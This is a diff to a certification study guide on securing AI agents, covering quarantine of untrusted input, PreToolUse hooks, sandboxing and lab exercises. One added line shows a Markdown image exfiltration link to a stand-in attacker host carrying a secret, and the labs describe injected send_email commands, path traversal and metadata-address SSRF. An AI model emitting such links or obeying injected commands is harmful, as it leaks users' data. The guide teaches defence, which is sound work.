@@ -42,13 +42,16 @@ config:
   flowchart:
     padding: 16
 ---
-flowchart TD
-    EXT["Untrusted Input\n(Web / PDF / DB)"] --> SEP["1. XML Delimiters\n+ Escaping"]
-    SEP --> QUAR["2. Tool-Less Quarantine\n(Summarize / Extract)"]
-    QUAR --> PRIV["3. Privileged Agent\n(Least-Privilege Tools)"]
-    PRIV --> HOOK["4. PreToolUse Hook +\nBackend Auth Gate"]
-    HOOK -->|"Policy Passed"| OUT["5. Output Filter /\nPII Redaction -> User"]
-    HOOK -->|"Blocked (on_failure=block\n/ Exit 2)"| DENY["Reject Action +\nRequire Approval"]
+flowchart LR
+    subgraph UN["Column A: Untrusted Zone"]
+        direction TB
+        U1["Web / PDF / DB Input"] --> U2["html.escape XML +\nQuarantine (tools=[])"]
+    end
+    subgraph PR["Column B: Deterministic Perimeter"]
+        direction TB
+        P1["PreToolUse (exit 2 / block)\n+ Narrow Session Tools"] --> P2["imageSources CSP + SSRF IP\n+ Path.resolve + Server Keys"]
+    end
+    UN -->|"Summarized Data Only"| PR
 ```
 
 With this end-to-end defense-in-depth pipeline in mind, we can now examine each of the three official `CCDV-F` security skills in detail, starting with how attackers attempt to hijack model reasoning.
@@ -147,7 +150,8 @@ For high-impact or irreversible mutations (such as issuing refunds, deleting rec
 
 #### Operating System (`OS`)-Level Sandboxing & Output Redaction
 When agents execute generated code or read untrusted files, pair the XML escaping ([Section 4.1](#41-prompt-injection-and-jailbreak-defense)) and `Path.resolve()` checks ([Section 5.2](#52-production-pattern-untrusted-content-quarantine-and-deterministic-pretooluse-guardrail)) with runtime isolation:
-- **OS-Level Isolation:** Wrap command runners in Linux namespaces, `seccomp` filters, read-only root filesystems, and egress allowlists via [Anthropic Sandbox Runtime (`srt`)](https://github.com/anthropics/sandbox-runtime) or microVMs.
+- **OS-Level Isolation & Render Exfiltration (`imageSources` / CSP):** Wrap command runners in Linux namespaces, `seccomp` filters, read-only root filesystems, and egress allowlists via [Anthropic Sandbox Runtime (`srt`)](https://github.com/anthropics/sandbox-runtime) or microVMs. In UI chat renderers, `sanitizeHtml: true` does **not** stop Markdown image exfiltration (`![](https://attacker.example/p.png?secret=...)`)—explicitly restrict **`imageSources` / Content Security Policy (`CSP`) `img-src`** to trusted hosts.
+- **Narrow Session-Scoped Tools:** Replace broad multi-tenant queries such as `query_hr(sql)` or `fetch_doc(employee_id=...)` with narrow server-injected tools (deriving `employee_id` or tenant `UUID` from the authenticated session rather than model arguments).
 - **Output PII Redaction:** Run a deterministic post-generation PII and token scrubber before logging or returning text to end users.
 
 Guardrails and sandboxes protect what the agent *does* at runtime, but none of those controls can save an application if its Anthropic API credentials are exposed to end users or over-scoped across environments.
@@ -360,11 +364,11 @@ exit 0
 
 ### 5.3 Hands-On Labs: Proxy Isolation, Quarantine, and Hook Guardrail Exercises
 
-Practice every Domain 7 guardrail offline (zero API spend) or in live mode using [D7-Security-and-Safety-Practice.ipynb](../Notebooks/D7-Security-and-Safety-Practice.ipynb):
+Practice every Domain 7 guardrail directly in the interactive [D7-Security-and-Safety-Practice.ipynb](../Notebooks/D7-Security-and-Safety-Practice.ipynb) notebook (full source code is also hosted on [GitHub](https://github.com/dip4k/claude_cert_developer_foundation_prep)):
 
-- **Lab 1: Indirect Injection & Quarantine Subagent** (Notebook Sections 1 & 4; Prerequisites: Python 3.12+ and the `unittest` standard library): You will parse an untrusted email in a simulated tool-less quarantine (`tools=[]`) into a validated schema while ignoring injected `send_email` commands.
-- **Lab 2: `PreToolUse` Blocking, SSRF, Path Traversal & HITL Gate** (Notebook Sections 2 & 4; Prerequisites: Python 3.12+, `urllib.parse`, and `pathlib`): You will block `../` traversal and `169.254.169.254` SSRF, return `on_failure="block"` on destructive SQL, and require `"ask"` plus an out-of-band confirmation token for refunds.
-- **Lab 3: Server-Side API Key Proxy & Output PII Redaction** (Notebook Sections 3 & 4; Prerequisites: Python 3.12+, `re`, and `unittest`): You will reject client-embedded and `admin_key` configurations, route requests through a server-side proxy boundary, and redact leaked PII and tokens from model output.
+- **Lab 1: Indirect Injection & Quarantine Subagent** (Notebook Sections 1 & 4): Parse an untrusted email in a simulated tool-less quarantine (`tools=[]`) into a validated schema while ignoring injected `send_email` commands.
+- **Lab 2: `PreToolUse` Blocking, SSRF, Path Traversal & HITL Gate** (Notebook Sections 2 & 4): Block `../` traversal and `169.254.169.254` SSRF, return `on_failure="block"` on destructive SQL, and require `"ask"` plus an out-of-band confirmation token for refunds.
+- **Lab 3: Server-Side API Key Proxy & Output PII Redaction** (Notebook Sections 3 & 4): Reject client-embedded and `admin_key` configurations, route requests through a server-side proxy boundary, and redact leaked PII and tokens from model output.
 
 ---
 
@@ -600,7 +604,8 @@ If you answered all four prompts cleanly from memory, verify your end-to-end rea
   - The Claude Agent SDK (`claude-agent-sdk` `0.2.x`) documents `AgentDefinition(tools=...)` for least-privilege scoping and `on_failure="block"` for fail-closed hooks at [https://github.com/anthropics/claude-agent-sdk-python](https://github.com/anthropics/claude-agent-sdk-python).
   - The Anthropic Sandbox Runtime (`srt`) provides operating-system-level namespaces, `seccomp` filters, and egress allowlists at [https://github.com/anthropics/sandbox-runtime](https://github.com/anthropics/sandbox-runtime).
   - Anthropic Data Retention and Privacy Controls document Zero Data Retention (`ZDR`), `29`-day Batch retention, and Enterprise Frontier Safeguards (`EFS`) at [https://privacy.anthropic.com/en/articles/10023548-how-long-do-you-store-personal-data](https://privacy.anthropic.com/en/articles/10023548-how-long-do-you-store-personal-data).
-  - Claude Academy provides official applied workflows and security training at [https://academy.claude.com](https://academy.claude.com).
+  - Official hook, sandboxing, and permission documentation is available in [Claude Code Documentation](https://code.claude.com/docs/en/) and [Claude Platform Documentation](https://platform.claude.com/docs/en/home).
+  - Anthropic Academy provides official applied workflows and security training at [https://academy.claude.com](https://academy.claude.com).
   - The OWASP Top 10 for Large Language Model (`LLM`) Applications (`2026 Ed.`) catalogs common LLM security risks at [https://genai.owasp.org/llm-top-10/](https://genai.owasp.org/llm-top-10/).
   - The OWASP Top 10 for Agentic Applications (`2026 Ed.`) defines the "Least Privilege -> Least Agency" principle at [https://genai.owasp.org/](https://genai.owasp.org/).
   - The OWASP MCP Top 10 (`MCP01:2025`–`MCP10:2025`) covers tool poisoning and indirect prompt injection across MCP servers at [https://owasp.org/www-project-mcp-top-10/](https://owasp.org/www-project-mcp-top-10/).
